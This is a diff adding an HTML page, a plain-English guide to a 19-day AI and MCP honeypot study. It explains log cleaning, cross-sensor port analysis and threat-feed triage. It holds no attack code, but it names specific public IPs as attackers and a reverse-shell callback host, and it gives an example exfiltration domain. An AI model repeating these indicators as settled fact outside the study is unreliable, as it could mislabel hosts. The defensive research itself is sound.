@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<!--
+License: GNU AGPLv3 (https://www.gnu.org/licenses/agpl-3.0.en.html)
+SPDX-License-Identifier: AGPL-3.0-or-later
+-->
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AgentPot Field Study (Plain-English Guide) — 19 Days of Live AI &amp; MCP Honeypot Traffic</title>
+  <meta name="description" content="Step-by-step plain-English detective guide for security students explaining how 43,805 AI honeypot events across 1,481 public IPs were cleaned, correlated across co-hosted T-Pot sensors, and verified across 7 threat-intelligence feeds." />
+  <meta name="author" content="Leif Davisson" />
+  <meta name="robots" content="index, follow" />
+  <meta name="theme-color" content="#060a08" />
+  <link rel="canonical" href="https://leifdavisson.github.io/agentpot/research/" />
+  <meta property="og:type" content="article" />
+  <meta property="og:site_name" content="AgentPot // Defensive AI &amp; MCP Deception Lab" />
+  <meta property="og:title" content="AgentPot Field Study (Plain-English Guide) — 19 Days of Live AI &amp; MCP Honeypot Traffic" />
+  <meta property="og:description" content="Step-by-step plain-English detective guide for security students explaining how 43,805 AI honeypot events across 1,481 public IPs were cleaned, correlated across co-hosted T-Pot sensors, and verified across 7 threat-intelligence feeds." />
+  <meta property="og:url" content="https://leifdavisson.github.io/agentpot/research/" />
+  <meta property="og:image" content="https://leifdavisson.github.io/agentpot/og-card.png" />
+  <style>
+    :root {
+      --bg: #060a08;
+      --bg-panel: #0b1310;
+      --bg-panel-alt: #0f1a15;
+      --grid: rgba(57, 255, 20, 0.05);
+      --border: rgba(52, 211, 153, 0.28);
+      --border-strong: #34d399;
+      --phosphor: #39ff14;
+      --mint: #34d399;
+      --amber: #fbbf24;
+      --cyan: #22d3ee;
+      --coral: #ff5e5b;
+      --text: #e7f7ee;
+      --muted: #9ab8a8;
+      --mono: "JetBrains Mono", "Fira Code", "Cascadia Mono", ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      --sans: "Inter", system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+    * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
+    body {
+      margin: 0;
+      background-color: var(--bg);
+      background-image:
+        radial-gradient(circle at 15% 8%, rgba(57, 255, 20, 0.09), transparent 34%),
+        radial-gradient(circle at 85% 14%, rgba(34, 211, 238, 0.08), transparent 34%),
+        linear-gradient(var(--grid) 1px, transparent 1px),
+        linear-gradient(90deg, var(--grid) 1px, transparent 1px);
+      background-size: 100% 100%, 100% 100%, 28px 28px, 28px 28px;
+      color: var(--text);
+      font-family: var(--sans);
+      line-height: 1.68;
+      overflow-x: hidden;
+    }
+    body.crt-on::after {
+      content: "";
+      position: fixed;
+      inset: 0;
+      pointer-events: none;
+      z-index: 999;
+      background: repeating-linear-gradient(0deg, rgba(0, 0, 0, 0.14) 0px, rgba(0, 0, 0, 0.14) 1px, transparent 1px, transparent 3px);
+    }
+    a { color: var(--cyan); text-decoration: none; }
+    a:hover { color: var(--phosphor); text-decoration: underline; }
+
+    .zine-ribbon {
+      background: #040705;
+      border-bottom: 1px solid var(--border);
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      padding: 8px 18px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 10px;
+      color: var(--muted);
+    }
+    .zine-ribbon strong { color: var(--phosphor); letter-spacing: 0.05em; }
+    .ribbon-links { display: flex; flex-wrap: wrap; gap: 14px; align-items: center; }
+    .crt-btn {
+      background: transparent;
+      color: var(--amber);
+      border: 1px solid rgba(251, 191, 36, 0.45);
+      border-radius: 4px;
+      font-family: var(--mono);
+      font-size: 0.74rem;
+      padding: 2px 8px;
+      cursor: pointer;
+    }
+
+    .container { max-width: 1080px; margin: 0 auto; padding: 24px 20px 80px; }
+
+    header.nav-bar {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 14px;
+      padding: 14px 18px;
+      background: rgba(11, 19, 16, 0.9);
+      border: 1px solid var(--border);
+      border-left: 4px solid var(--phosphor);
+      margin-bottom: 20px;
+    }
+    .brand { font-family: var(--mono); font-weight: 800; font-size: 1.02rem; color: var(--text); }
+    .brand span { color: var(--phosphor); }
+    nav.nav-links { display: flex; flex-wrap: wrap; gap: 14px; align-items: center; font-family: var(--mono); font-size: 0.83rem; }
+
+    .edition-bar {
+      background: var(--bg-panel);
+      border: 1px solid var(--border-strong);
+      padding: 14px 18px;
+      margin-bottom: 22px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+    }
+    .edition-label { font-family: var(--mono); font-size: 0.82rem; color: var(--amber); }
+    .edition-actions { display: flex; flex-wrap: wrap; gap: 10px; }
+
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-family: var(--mono);
+      font-weight: 700;
+      font-size: 0.8rem;
+      padding: 8px 13px;
+      border-radius: 4px;
+      border: 1px solid var(--border-strong);
+      text-decoration: none !important;
+    }
+    .btn-primary {
+      background: var(--phosphor);
+      color: #031206 !important;
+      border-color: var(--phosphor);
+    }
+    .btn-ghost {
+      background: var(--bg-panel-alt);
+      color: var(--text) !important;
+      border-color: var(--border);
+    }
+
+    .toc-box {
+      background: rgba(11, 19, 16, 0.82);
+      border: 1px solid var(--border);
+      padding: 14px 18px;
+      margin-bottom: 28px;
+    }
+    .toc-title {
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      color: var(--mint);
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      margin-bottom: 8px;
+    }
+    .toc-links {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px 16px;
+      font-family: var(--mono);
+      font-size: 0.8rem;
+    }
+
+    article.paper {
+      background: rgba(11, 19, 16, 0.76);
+      border: 1px solid var(--border);
+      padding: 32px 34px;
+    }
+    @media (max-width: 700px) {
+      article.paper { padding: 20px 16px; }
+    }
+
+    article.paper h1 {
+      font-size: clamp(1.65rem, 3vw, 2.3rem);
+      line-height: 1.2;
+      margin: 0 0 14px;
+      color: #ffffff;
+    }
+    article.paper h2 {
+      font-family: var(--mono);
+      font-size: 1.24rem;
+      color: var(--text);
+      border-left: 4px solid var(--phosphor);
+      padding-left: 12px;
+      margin: 36px 0 14px;
+    }
+    article.paper h3 {
+      font-family: var(--mono);
+      font-size: 1.02rem;
+      color: var(--mint);
+      margin: 24px 0 10px;
+    }
+    article.paper p { margin: 0 0 14px; color: var(--text); }
+    article.paper ul, article.paper ol { margin: 0 0 16px; padding-left: 22px; }
+    article.paper li { margin-bottom: 7px; color: var(--text); }
+    article.paper li ul { margin-top: 6px; margin-bottom: 6px; }
+    article.paper code {
+      font-family: var(--mono);
+      font-size: 0.84em;
+      background: rgba(52, 211, 153, 0.11);
+      border: 1px solid rgba(52, 211, 153, 0.24);
+      padding: 1px 5px;
+      border-radius: 3px;
+      color: #d7fbe4;
+    }
+    pre.code-block {
+      background: #050807;
+      border: 1px solid var(--border-strong);
+      padding: 14px 16px;
+      overflow-x: auto;
+      font-family: var(--mono);
+      font-size: 0.81rem;
+      line-height: 1.52;
+      margin: 14px 0 18px;
+    }
+    pre.code-block code {
+      background: none;
+      border: none;
+      padding: 0;
+      color: #c8f7d8;
+    }
+    .math-block {
+      background: #07100c;
+      border: 1px dashed var(--border-strong);
+      padding: 12px 16px;
+      text-align: center;
+      margin: 14px 0 18px;
+      font-family: var(--mono);
+      font-size: 0.92rem;
+    }
+    .math-inline {
+      font-family: var(--mono);
+      color: var(--amber);
+    }
+    hr.rule-line {
+      border: none;
+      border-top: 1px solid var(--border);
+      margin: 28px 0;
+    }
+    .diagram-card {
+      margin: 20px 0 24px;
+      background: #050907;
+      border: 1px solid var(--border-strong);
+      padding: 14px;
+    }
+    .diagram-caption {
+      font-family: var(--mono);
+      font-size: 0.75rem;
+      color: var(--amber);
+      margin-bottom: 10px;
+      letter-spacing: 0.04em;
+    }
+    .table-wrap {
+      overflow-x: auto;
+      margin: 16px 0 22px;
+      border: 1px solid var(--border);
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.87rem;
+      background: #08100d;
+    }
+    th, td {
+      padding: 10px 12px;
+      border-bottom: 1px solid rgba(52, 211, 153, 0.18);
+      vertical-align: top;
+      text-align: left;
+    }
+    th {
+      background: #0d1a14;
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      color: var(--phosphor);
+      text-transform: uppercase;
+      letter-spacing: 0.03em;
+    }
+    tr:hover td { background: rgba(52, 211, 153, 0.04); }
+
+    footer {
+      border-top: 1px solid var(--border);
+      margin-top: 40px;
+      padding-top: 22px;
+      font-family: var(--mono);
+      font-size: 0.8rem;
+      color: var(--muted);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      gap: 14px;
+    }
+  </style>
+</head>
+<body class="crt-on">
+  <div class="zine-ribbon">
+    <div><strong>⚡ AGENTPOT FIELD RESEARCH</strong> // 18.7-DAY EMPIRICAL AI &amp; MCP HONEYPOT STUDY</div>
+    <div class="ribbon-links">
+      <a href="../index.html">← AgentPot Home</a>
+      <a href="https://github.com/leifdavisson/agentpot">GitHub Repo</a>
+      <a href="../llms.txt">llms.txt</a>
+      <button type="button" class="crt-btn" id="crtToggle" aria-pressed="true">[CRT FX: ON]</button>
+    </div>
+  </div>
+
+  <div class="container">
+    <header class="nav-bar">
+      <div class="brand"><span>[</span>AGENTPOT<span>]</span> // EMPIRICAL THREAT RESEARCH</div>
+      <nav class="nav-links" aria-label="Primary">
+        <a href="../index.html">Overview</a>
+        <a href="index.html">Plain-English Guide</a>
+        <a href="technical.html">Technical Paper</a>
+        <a href="https://github.com/leifdavisson/agentpot">Source Code</a>
+      </nav>
+    </header>
+
+    <div class="edition-bar" role="navigation" aria-label="Edition Switcher">
+      <div class="edition-label">SELECT EDITION (IDENTICAL DATASET · N = 43,805 WAN EVENTS / 1,481 PUBLIC IPs):</div>
+      <div class="edition-actions">
+        <a class="btn btn-primary" href="index.html">1. Plain-English Walkthrough</a>
+        <a class="btn btn-ghost" href="technical.html">2. Technical &amp; Empirical Paper</a>
+        <a class="btn btn-ghost" href="plain-english.md">↓ Raw Markdown (.md)</a>
+      </div>
+    </div>
+
+    <nav class="toc-box" aria-label="Table of Contents">
+      <div class="toc-title">Jump to Section</div>
+      <div class="toc-links"><a href="#why-we-ran-this-experiment-and-how-to-read-this-guide">Why We Ran This Experiment (And How to Read This Guide)</a><a href="#quick-glossary-zero-jargon-assumed">Quick Glossary (Zero Jargon Assumed)</a><a href="#our-6-step-detective-path">Our 6-Step Detective Path</a><a href="#step-1-cleaning-the-data-and-two-traps-that-almost-ruined-our-math">Step 1: Cleaning the Data (And Two Traps That Almost Ruined Our Math)</a><a href="#step-2-did-they-target-ai-specifically-or-spray-every-port">Step 2: Did They Target AI Specifically, or Spray Every Port?</a><a href="#step-3-what-do-standard-reputation-feeds-blocklists-know-about-them">Step 3: What Do Standard Reputation Feeds &amp; Blocklists Know About Them?</a><a href="#step-4-looking-back-at-the-attackers-own-servers-passively">Step 4: Looking Back at the Attackers&#x27; Own Servers (Passively!)</a><a href="#step-5-checking-malware-c2-databases-and-catching-an-exploit-wave-21-hours-early">Step 5: Checking Malware C2 Databases (And Catching an Exploit Wave 21 Hours Early!)</a><a href="#step-6-the-final-evidence-scorecard-what-holds-up-and-what-doesn-t">Step 6: The Final Evidence Scorecard (What Holds Up—and What Doesn&#x27;t)</a><a href="#three-practical-takeaways-for-your-own-security-projects">Three Practical Takeaways for Your Own Security Projects</a><a href="#ready-for-the-wire-level-details-full-bibliography">Ready for the Wire-Level Details &amp; Full Bibliography?</a><a href="#key-references-further-reading">Key References &amp; Further Reading</a></div>
+    </nav>
+
+    <article class="paper">
+<h1 id="what-happens-when-you-put-a-fake-ai-agent-server-on-the-internet-for-19-days">What Happens When You Put a Fake AI Agent Server on the Internet for 19 Days</h1>
+<p><strong>Plain-English Edition — A Step-by-Step Detective Guide for Graduate Security Students</strong></p>
+<ul>
+<li><strong>Companion Technical Edition:</strong> <a href="technical.md">Read the Full Technical &amp; Empirical Paper (<code>technical.md</code>)</a> · <a href="technical.html">Web Edition (<code>technical.html</code>)</a></li>
+<li><strong>GitHub Pages Web View:</strong> <a href="https://leifdavisson.github.io/agentpot/research/" target="_blank" rel="noopener"><code>https://leifdavisson.github.io/agentpot/research/</code></a></li>
+<li><strong>Study Window:</strong> December 6, 2026 (<code>10:54 UTC</code>) through December 25, 2026 (<code>03:43 UTC</code>) — <strong>18.70 days</strong></li>
+<li><strong>Sensor Software:</strong> <a href="https://github.com/leifdavisson/agentpot" target="_blank" rel="noopener">AgentPot <code>v0.2.0</code> → <code>v0.2.6</code></a> running inside <a href="https://github.com/telekom-security/tpotce" target="_blank" rel="noopener">Telekom Security T-Pot</a></li>
+<li><strong>License:</strong> <a href="https://www.gnu.org/licenses/agpl-3.0.en.html" target="_blank" rel="noopener">GNU Affero General Public License v3.0 (GNU AGPLv3)</a></li>
+</ul>
+<hr class="rule-line" />
+<h2 id="why-we-ran-this-experiment-and-how-to-read-this-guide">Why We Ran This Experiment (And How to Read This Guide)</h2>
+<p>Organizations are putting AI gateways, local model servers like <a href="https://ollama.com/" target="_blank" rel="noopener">Ollama</a>, proxy routers like <a href="https://docs.litellm.ai/" target="_blank" rel="noopener">LiteLLM</a>, chat dashboards like <a href="https://openwebui.com/" target="_blank" rel="noopener">Open WebUI</a>, and tool servers speaking Anthropic&#x27;s <a href="https://modelcontextprotocol.io/" target="_blank" rel="noopener">Model Context Protocol (MCP)</a> directly onto the public internet. Sometimes developers forget authentication; sometimes they assume nobody knows an non-standard port like <code>11434</code> or <code>18789</code> is open.</p>
+<p>We wanted to answer five concrete questions using real measurements rather than vendor marketing claims:</p>
+<ol>
+<li><strong>Are attackers actively hunting AI ports specifically, or just stumbling across them while scanning every port on the internet?</strong></li>
+<li><strong>Who is knocking? Are they simple scripts, thieves trying to steal free GPU/API compute (&quot;LLMjackers&quot;), or autonomous AI agents calling tools on their own?</strong></li>
+<li><strong>Where do these attacks come from—rented cloud servers, VPNs, Tor, or other already-hacked AI machines?</strong></li>
+<li><strong>If a defender relies on standard IP blocklists and reputation feeds, how much of this AI-targeted attack traffic do those feeds miss?</strong></li>
+<li><strong>Can a lightweight fake server (&quot;honeypot&quot;) trick sophisticated attackers into revealing their tools without spending a single dollar on real GPUs—and without falsely flagging legitimate security researchers?</strong></li>
+</ol>
+<p>This guide walks through <strong>every step of our investigation—the Who, What, How, and Why</strong>—so you can follow the exact reasoning from raw log files to verified conclusions, spot the data traps that almost fooled us, and reproduce the method in your own lab.</p>
+<hr class="rule-line" />
+<h2 id="quick-glossary-zero-jargon-assumed">Quick Glossary (Zero Jargon Assumed)</h2>
+<ul>
+<li><strong>Honeypot (<a href="https://github.com/leifdavisson/agentpot" target="_blank" rel="noopener">AgentPot</a>):</strong> A decoy server with no real business users. Because no legitimate coworker has any reason to connect to it, every visitor from the public internet is either a researcher mapping the web, an automated scanner, or an attacker. Unlike older AI honeypots (<a href="https://github.com/0x4D31/galah" target="_blank" rel="noopener">Galah</a>, <a href="https://github.com/mariocandela/beelzebub" target="_blank" rel="noopener">Beelzebub</a>) that pay an actual LLM to generate replies, AgentPot uses fast, deterministic Python state machines (<code>&lt; 30 MiB</code> RAM, <code>$0</code> GPU cost, zero outbound network connections).</li>
+<li><strong>T-Pot (<a href="https://github.com/telekom-security/tpotce" target="_blank" rel="noopener">Telekom Security T-Pot</a>):</strong> An open-source multi-honeypot platform. During our 19-day run, T-Pot exposed our <code>6</code> AI ports alongside <code>~39</code> specific non-AI honeypot ports (SSH, databases, web apps, industrial systems, Windows SMB), a dynamic high-port TCP catcher (<code>Honeytrap</code>) covering unbound TCP ports <code>1024–63999</code> (cutting off at <code>64000</code> below T-Pot&#x27;s admin range), and passive packet sniffers (<code>P0f</code> and <a href="https://suricata.io/" target="_blank" rel="noopener">Suricata</a>) watching forwarded ports <code>1–64000</code> (even closed ports below <code>1024</code>). Running AgentPot inside T-Pot lets us check whether an IP <em>only</em> touched our 6 AI ports or also probed non-AI ports on the same IP.</li>
+<li><strong>Model Context Protocol (<a href="https://modelcontextprotocol.io/" target="_blank" rel="noopener">MCP</a>):</strong> The standard JSON-RPC protocol that lets AI agents discover and execute external tools (for example, <code>list_cloud_buckets</code> or <code>query_internal_db</code>).</li>
+<li><strong>LLMjacking:</strong> A term coined by the <a href="https://sysdig.com/blog/llmjacking-stolen-cloud-credentials-used-in-new-ai-attack/" target="_blank" rel="noopener">Sysdig Threat Research Team (2024)</a> describing attackers who hijack exposed LLM endpoints or stolen cloud API keys to run free AI workloads or resell access on underground proxy markets.</li>
+<li><strong>Canary Token (&quot;Honey-Credential&quot;):</strong> A unique fake API key (such as <code>sk-ops-canary-...</code>) handed to an attacker inside a decoy config file or tool output. If that exact fake key shows up hours later from a <em>different</em> IP address in another country, we prove both IPs belong to the same operation.</li>
+<li><strong>OAST (Out-of-Band Application Security Testing / Callback Exfiltration):</strong> When an attacker tricks a server or AI model into making an outbound web request to a domain the attacker controls (for example, <code>relaypipe.ai</code>), smuggling secrets out in the URL or request body.</li>
+</ul>
+<hr class="rule-line" />
+<h2 id="our-6-step-detective-path">Our 6-Step Detective Path</h2>
+
+<figure class="diagram-card" aria-label="6-Step Empirical Detective Pipeline">
+  <div class="diagram-caption">FIGURE 1 // 6-STEP EMPIRICAL INVESTIGATION PATH (FROM RAW LOGS TO GRADED CLAIMS)</div>
+  <svg viewBox="0 0 960 220" role="img" aria-labelledby="svgPlainTitle" style="width:100%;height:auto;display:block;">
+    <title id="svgPlainTitle">Six-step detective pipeline from 46,163 raw logs to 5 graded assertions</title>
+    <defs>
+      <marker id="arrG" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+        <path d="M 0 1 L 10 5 L 0 9 z" fill="#39ff14"/>
+      </marker>
+    </defs>
+    <g font-family="JetBrains Mono, ui-monospace, monospace" font-size="11">
+      <rect x="10" y="22" width="285" height="72" rx="4" fill="#0b1310" stroke="#34d399"/>
+      <text x="22" y="44" fill="#39ff14" font-weight="700">STEP 1 // CLEAN &amp; DEDUPLICATE</text>
+      <text x="22" y="63" fill="#e7f7ee">46,163 raw rows -&gt; 43,805 WAN events</text>
+      <text x="22" y="80" fill="#9ab8a8">1,481 public IPs + 42 Censys controls</text>
+
+      <line x1="295" y1="58" x2="332" y2="58" stroke="#39ff14" stroke-width="2" marker-end="url(#arrG)"/>
+
+      <rect x="336" y="22" width="285" height="72" rx="4" fill="#0b1310" stroke="#34d399"/>
+      <text x="348" y="44" fill="#39ff14" font-weight="700">STEP 2 // T-POT CROSS-SENSOR CHECK</text>
+      <text x="348" y="63" fill="#e7f7ee">60/63 (95.2%) hit ONLY AI ports</text>
+      <text x="348" y="80" fill="#9ab8a8">vs. 0/42 (0.0%) in Censys control group</text>
+
+      <line x1="621" y1="58" x2="658" y2="58" stroke="#39ff14" stroke-width="2" marker-end="url(#arrG)"/>
+
+      <rect x="662" y="22" width="288" height="72" rx="4" fill="#0b1310" stroke="#34d399"/>
+      <text x="674" y="44" fill="#39ff14" font-weight="700">STEP 3 // NOISE &amp; BLOCKLIST TRIAGE</text>
+      <text x="674" y="63" fill="#e7f7ee">GreyNoise v3 + IPinfo + AbuseIPDB</text>
+      <text x="674" y="80" fill="#9ab8a8">87.3% Hosting; #1 MCP agent = 404 / 0%</text>
+
+      <path d="M 806 94 L 806 114 L 152 114 L 152 128" fill="none" stroke="#39ff14" stroke-width="1.6" stroke-dasharray="5,4" marker-end="url(#arrG)"/>
+
+      <rect x="10" y="132" width="285" height="72" rx="4" fill="#0b1310" stroke="#22d3ee"/>
+      <text x="22" y="154" fill="#22d3ee" font-weight="700">STEP 4 // PASSIVE SERVER PIVOTS</text>
+      <text x="22" y="173" fill="#e7f7ee">Shodan + Censys Platform v3 (0 packets)</text>
+      <text x="22" y="190" fill="#9ab8a8">Exposed ARTEX :9090, OpenClaw, Hermes DNS</text>
+
+      <line x1="295" y1="168" x2="332" y2="168" stroke="#39ff14" stroke-width="2" marker-end="url(#arrG)"/>
+
+      <rect x="336" y="132" width="285" height="72" rx="4" fill="#0b1310" stroke="#22d3ee"/>
+      <text x="348" y="154" fill="#22d3ee" font-weight="700">STEP 5 // MALWARE C2 &amp; OAST PIVOTS</text>
+      <text x="348" y="173" fill="#e7f7ee">abuse.ch ThreatFox + VirusTotal v3</text>
+      <text x="348" y="190" fill="#9ab8a8">CVE-2026-42271 caught 20h 53m early</text>
+
+      <line x1="621" y1="168" x2="658" y2="168" stroke="#39ff14" stroke-width="2" marker-end="url(#arrG)"/>
+
+      <rect x="662" y="132" width="288" height="72" rx="4" fill="#0f1a15" stroke="#fbbf24" stroke-width="1.6"/>
+      <text x="674" y="154" fill="#fbbf24" font-weight="700">STEP 6 // EVIDENCE SCORECARD</text>
+      <text x="674" y="173" fill="#e7f7ee">4 Supported · 1 Qualified &amp; Refined</text>
+      <text x="674" y="190" fill="#9ab8a8">Zero unbacked claims · 0% ASM false pos.</text>
+    </g>
+  </svg>
+</figure>
+
+<hr class="rule-line" />
+<h2 id="step-1-cleaning-the-data-and-two-traps-that-almost-ruined-our-math">Step 1: Cleaning the Data (And Two Traps That Almost Ruined Our Math)</h2>
+<h3 id="what-we-did">What We Did</h3>
+<p>We collected <strong>18.70 days</strong> of continuous logs (<code>2026-12-06</code> to <code>2026-12-25</code>) from AgentPot&#x27;s six AI ports:</p>
+<ul>
+<li><code>:3000</code> (<a href="https://openwebui.com/" target="_blank" rel="noopener">Open WebUI</a> &amp; <a href="https://modelcontextprotocol.io/" target="_blank" rel="noopener">MCP</a>)</li>
+<li><code>:4000</code> (<a href="https://docs.litellm.ai/" target="_blank" rel="noopener">LiteLLM</a> &amp; OpenAI-compatible <code>/v1/chat/completions</code>)</li>
+<li><code>:5678</code> (<a href="https://n8n.io/" target="_blank" rel="noopener">n8n</a> workflow automation)</li>
+<li><code>:8000</code> (vLLM, <a href="https://www.trychroma.com/" target="_blank" rel="noopener">ChromaDB</a> vector database, &amp; <a href="https://www.comfy.org/" target="_blank" rel="noopener">ComfyUI</a>)</li>
+<li><code>:11434</code> (<a href="https://ollama.com/" target="_blank" rel="noopener">Ollama</a> local LLM server)</li>
+<li><code>:18789</code> (<a href="https://github.com/openclaw/openclaw" target="_blank" rel="noopener">OpenClaw</a> HTTP &amp; WebSocket agent control plane)</li>
+</ul>
+<p>Starting from <strong><code>46,163</code> raw JSON log lines</strong>, we removed <strong><code>436</code></strong> internal local-network health checks and <strong><code>1,922</code></strong> duplicate lines caused by log-file rotation, leaving <strong><code>43,805</code> clean public-internet requests from <code>1,481</code> unique IPv4 addresses</strong>.</p>
+<h3 id="why-step-1-saved-us-from-three-classic-research-mistakes">Why Step 1 Saved Us From Three Classic Research Mistakes</h3>
+<ol>
+<li><strong>Trap #1 — Log-Rotation Double Counting:</strong> When AgentPot&#x27;s log file hit <code>50 MiB</code> and rolled over from <code>agentpot.json</code> to <code>agentpot.json.1</code>, Elasticsearch briefly re-indexed the rotated file (<code>43,734</code> duplicate rows in the database). Deduplicating directly from raw log timestamps, source ports, and payloads prevented a 2x inflation error.</li>
+<li><strong>Trap #2 — The &quot;One Runaway Loop&quot; Distortion (<code>20.98.142.192</code>):</strong> A single Microsoft Azure virtual machine (<code>20.98.142.192</code>) sent <strong><code>27,751</code> identical math tests</strong> (<code>What is 483 * 927 + 1145?</code>) to port <code>4000</code>—accounting for <strong><code>63.35%</code> of all requests</strong> in the entire 19-day study!<ul><li><em>Lesson for students:</em> Never report raw &quot;percentage of attacks&quot; by event volume alone. One broken <code>while True</code> loop will dominate your charts. Always count <strong>unique IP addresses</strong> first, and report event counts both <em>with</em> (<code>43,805</code>) and <em>without</em> (<code>16,054</code>) runaway outliers.</li></ul></li>
+<li><strong>Trap #3 — Retroactive Blindness During Live Updates:</strong> We added new decoy traps midway through the study (<code>v0.2.4</code>–<code>v0.2.6</code>). Three major attackers hit endpoints like <code>/mcp-rest/test/tools/list</code> and <code>/tools/invoke</code> <em>before</em> those specific decoys shipped, so their early hits received <code>404</code> and a score of <code>0</code>. Writing a retroactive check over raw paths and User-Agents recovered all three—and two of them turned out to be the most important discoveries in the entire dataset.</li>
+</ol>
+<h3 id="who-made-our-high-signal-target-list-cohort-a">Who Made Our High-Signal Target List (&quot;Cohort A&quot;)</h3>
+<p>We split all <code>1,481</code> public IPs into three clear groups so we had both an experimental group and a built-in control group:</p>
+<div class="table-wrap"><table><thead><tr><th>Group</th><th style="text-align:right">Unique IPs</th><th style="text-align:right">Clean Requests</th><th>Who They Are</th></tr></thead><tbody><tr><td><strong>Cohort A — Non-Benign High-Signal Actors</strong></td><td style="text-align:right"><strong><code>63</code> IPs</strong></td><td style="text-align:right"><code>31,193</code> (<code>3,442</code> excl. the Azure loop)</td><td>Every IP that called MCP tools, sent LLM prompts, tried AI exploits/SSRF/SSH-key drops, followed decoy breadcrumbs, or replayed canary keys.</td></tr><tr><td><strong>Cohort A — <a href="https://censys.com/" target="_blank" rel="noopener">Censys</a> Control Group</strong></td><td style="text-align:right"><strong><code>42</code> IPs</strong></td><td style="text-align:right"><code>499</code></td><td>Verified internet-mapping scanners owned by <code>Censys, Inc.</code> that politely read one MCP resource. Used as our <strong>scientific control group</strong>.</td></tr><tr><td><strong>Cohort B — Background Traffic</strong></td><td style="text-align:right"><strong><code>1,376</code> IPs</strong></td><td style="text-align:right"><code>12,113</code></td><td><code>359</code> other legitimate security-research scanners (<code>Infrawatch</code>, <code>Palo Alto Cortex Xpanse</code>) + <code>1,017</code> generic web sweepers checking <code>/</code> or <code>/favicon.ico</code>.</td></tr></tbody></table></div>
+<hr class="rule-line" />
+<h2 id="step-2-did-they-target-ai-specifically-or-spray-every-port">Step 2: Did They Target AI Specifically, or Spray Every Port?</h2>
+<h3 id="what-we-did-two-port-architecture-details-to-keep-straight">What We Did &amp; Two Port-Architecture Details to Keep Straight</h3>
+<p>We checked every single one of those <code>1,481</code> IP addresses against all the <em>other</em> honeypots and passive wire sniffers running on the same T-Pot server:</p>
+<ol>
+<li><strong>Not all <code>64,000</code> ports were &quot;open&quot;:</strong> Only <code>~39</code> specific non-AI service ports had dedicated honeypot containers listening, while <code>Honeytrap</code> dynamically answered unbound <strong>high TCP ports <code>1024–63999</code></strong> (cutting off at <code>64000</code>, so ports <code>64000–65535</code> and ~1,000 unallocated privileged ports <code>&lt; 1024</code> were closed, and <code>7,432</code> distinct high TCP ports completed handshakes during our study). However, T-Pot&#x27;s passive packet sniffers (<code>P0f</code> and <a href="https://suricata.io/" target="_blank" rel="noopener">Suricata</a>) still saw incoming <code>SYN</code> packets across forwarded ports <code>1–64000</code> (<code>62,507</code> distinct destination ports observed on the wire, even when a port was closed!).</li>
+<li><strong>Don&#x27;t count passive sniffers on AI ports as non-AI hits:</strong> <code>P0f</code> and Suricata also log packets on AgentPot&#x27;s own 6 ports. If you carelessly ask the database <em>&quot;Did this IP show up outside AgentPot?&quot;</em>, 100% of IPs say &quot;yes&quot; because Suricata saw their TCP packet to port <code>3000</code>! Instead, we asked: <strong>&quot;How many ports OUTSIDE <code>{3000, 4000, 5678, 8000, 11434, 18789}</code> did this IP touch across any honeypot or passive wire sensor?&quot;</strong></li>
+</ol>
+<h3 id="what-the-evidence-showed-finding-1">What the Evidence Showed (Finding #1)</h3>
+<ul>
+<li><strong><code>60 out of 63</code> (<code>95.2%</code>)</strong> of our non-benign high-signal AI actors sent <strong>zero packets to any non-AI port</strong> on <code>hive</code> (neither the <code>~39</code> bound non-AI honeypots, nor <code>Honeytrap</code>&#x27;s <code>1024–63999</code> TCP catcher, nor closed <code>&lt; 1024</code> ports). They came straight for AI ports and ignored SSH, Windows SMB, databases, and industrial protocols completely.</li>
+<li><strong><code>0 out of 42</code> (<code>0.0%</code>)</strong> of the Censys control-group scanners were AI-exclusive (<code>100%</code> of them also hit T-Pot&#x27;s <code>Honeytrap</code> non-AI ports because Censys maps the whole internet).</li>
+<li>Even the <strong>reverse-shell callback server (<code>85.120.216.53</code>)</strong> embedded inside an attacker&#x27;s exploit payload had <strong><code>0</code> packets anywhere on our server</strong>—proving the attacker kept their &quot;listener&quot; server completely separate from the disposable cloud server (<code>134.122.123.218</code>) that fired the exploit.</li>
+</ul>
+<hr class="rule-line" />
+<h2 id="step-3-what-do-standard-reputation-feeds-blocklists-know-about-them">Step 3: What Do Standard Reputation Feeds &amp; Blocklists Know About Them?</h2>
+<h3 id="what-we-did">What We Did</h3>
+<p>Without sending a single packet to any attacker (strictly passive OSINT!), we queried three major triage databases for our <code>63</code> high-signal actors, the C2 IP <code>85.120.216.53</code>, and <code>5</code> sampled Censys control IPs:</p>
+<ul>
+<li><strong><a href="https://www.greynoise.io/" target="_blank" rel="noopener">GreyNoise v3</a>:</strong> Tracks mass internet scanners and tags known exploit campaigns. <em>(Note on honest accounting: our GreyNoise account hit its monthly 50-search quota ceiling after <code>45</code> Cohort A IPs, returning <code>HTTP 429</code> on the trailing <code>18</code> lower-volume IPs. Rather than guessing or bypassing quota rules, we report GreyNoise percentages strictly out of the <code>N = 45</code> evaluated actors.)</em></li>
+<li><strong><a href="https://ipinfo.io/" target="_blank" rel="noopener">IPinfo</a>:</strong> Tells us which network provider (ASN) and country owns each IP.</li>
+<li><strong><a href="https://www.abuseipdb.com/" target="_blank" rel="noopener">AbuseIPDB</a>:</strong> Crowdsourced firewall blocklist (<code>0%</code> = clean, <code>100%</code> = heavily reported).</li>
+</ul>
